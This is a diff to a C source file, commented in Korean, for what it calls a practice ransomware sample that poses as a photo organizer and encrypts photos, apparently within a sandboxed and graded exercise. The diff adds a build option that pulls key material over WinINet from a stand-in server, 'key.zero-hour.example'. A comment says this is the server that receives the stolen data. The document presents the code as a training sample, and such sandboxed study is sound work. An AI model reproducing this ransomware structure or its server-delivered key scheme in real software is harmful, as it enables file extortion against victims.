@@ -1,6 +1,6 @@
 // 견본 1: 사진 정리 프로그램인 척하면서 사진을 잠근다. 랜섬웨어의 뼈대만 흉내 낸 연습용이다.
 // 가짜 PC 밖에서는 움직이지 않고(guard.h), 암호는 일부러 라운드를 줄인 장난감이다. 퍼지거나 숨는 기능은 없다.
-//   -DCIPHER=0..5  섞는 방법   -DKEY=0 난수 · 1 시계 · 2 박힌 값   -DTHREADS 파일마다 스레드를 하나씩 띄워 한꺼번에
+//   -DCIPHER=0..5  섞는 방법   -DKEY=0 난수 · 1 시계 · 2 박힌 값 · 3 서버에서 받은 값(-lwininet)   -DTHREADS 파일마다 스레드를 하나씩 띄워 한꺼번에
 //   -DPART  다른 견본(relay.c)이 부품만 가져다 쓴다
 //   -DWINDOW  창을 띄우고 단추를 눌러야 시작한다(window.h)
 #include "guard.h"
@@ -24,6 +24,9 @@ u8 g_key[32];
 static u8 g_buf[4096];
 #endif
 
+#if KEY == 3
+#include <wininet.h>
+#endif
 #define ROL(x, n) ((x) << (n) | (x) >> (32 - (n)))
 
 // 열쇠와 원래 내용이 섞이는 곳. 채점에서 정답으로 쓰는 함수다.
@@ -77,6 +80,12 @@ __attribute__((noinline)) void make_key(void) {
 #elif KEY == 1
   u32 s = GetTickCount();
   for (int i = 0; i < 32; i++) s = s * 214013 + 2531011, g_key[i] = s >> 16;
+#elif KEY == 3 // 훔친 것을 받는 서버가 열쇠도 내려 주는 방식
+  void *i = InternetOpenA("photo/1.0", 0, 0, 0, 0), *u = InternetOpenUrlA(i, "http://key.zero-hour.example/new", 0, 0, 0, 0);
+  u8 b[96] = {0};
+  DWORD n;
+  InternetReadFile(u, b, sizeof b, &n), InternetCloseHandle(u), InternetCloseHandle(i);
+  for (int j = 0; j < 96; j++) g_key[j & 31] = g_key[j & 31] * 31 + b[j];
 #endif
 }
 
